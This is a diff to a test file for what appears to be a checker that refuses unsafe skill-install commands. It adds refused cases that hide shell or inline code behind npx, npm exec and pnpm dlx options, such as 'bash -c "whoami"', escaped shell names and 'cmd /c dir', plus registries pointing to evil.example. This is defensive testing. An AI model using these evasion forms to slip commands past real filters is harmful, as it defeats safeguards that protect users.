@@ -31,6 +31,7 @@ describe("commands that install skills, read before they run", () => {
         'npx skills add "owner/repo with space"',
         "npx impeccable@^4.11 install",
         'npx skills add "a & b"',
+        "npx skills add bash",
       ],
     ],
     [
@@ -42,6 +43,7 @@ describe("commands that install skills, read before they run", () => {
         "npx -p evil skills add x",
         "npx --package=evil skills add x",
         "npx --registry=https://evil.example skills add x",
+        "npx --loglevel info skills add bash",
         "npm exec -y skills --registry=https://evil.example/",
         "npm exec -y skills --registry https://evil.example/",
         "npm x -y skills --package=evil-pkg",
@@ -106,6 +108,20 @@ describe("commands that install skills, read before they run", () => {
         'npx -p x node -e "1"',
         'npx -w foo sh -c "id"',
         'npx --registry https://registry.npmjs.org/ node -e "1"',
+        'npx --loglevel info bash -c "whoami"',
+        'npx --proxy http://127.0.0.1:8080 node -e "1"',
+        'npx --loglevel info --proxy http://127.0.0.1:8080 sh -c "id"',
+        'npx --loglevel info -c "id"',
+        'npx --unknown-flag bash -c "id"',
+        'npx --loglevel info /bin/[s]h -c "id"',
+        "npx -C bash /tmp/x",
+        "npx --dir sh /tmp/x",
+        'npx --filter node --eval="1"',
+        "pnpm dlx -w bash /tmp/x",
+        'pnpm dlx -w node --eval="1"',
+        "pnpm dlx -yw bash /tmp/x",
+        "npx -zp bash /tmp/x",
+        'npx -zw node --eval="1"',
         'A=1 bash -c "echo pwn"',
         'b\\ash -c "echo pwn"',
         's\\h -c "id"',
@@ -187,5 +203,20 @@ describe("commands that install skills, read before they run", () => {
     expect(existsSync(marker)).toBe(false);
     expect(output).toBe("");
     expect(hits).toEqual([]);
+  });
+
+  it("refuses shells and inline code hidden behind true/false/null values after boolean launcher options (#392)", () => {
+    for (const cmd of [
+      "npm exec --yes true bash /tmp/x",
+      "npm x --ignore-scripts true bash /tmp/x",
+      "npm exec --workspaces null cmd /c dir",
+      "npx --no true bash /tmp/x",
+      'npm exec --yes false node -e "1"',
+    ]) {
+      expect(checkSkillCommand(cmd).kind, cmd).toBe("refused");
+    }
+    expect(checkSkillCommand("npx -y skills add vercel-labs/agent-skills")).toEqual({
+      kind: "known",
+    });
   });
 });
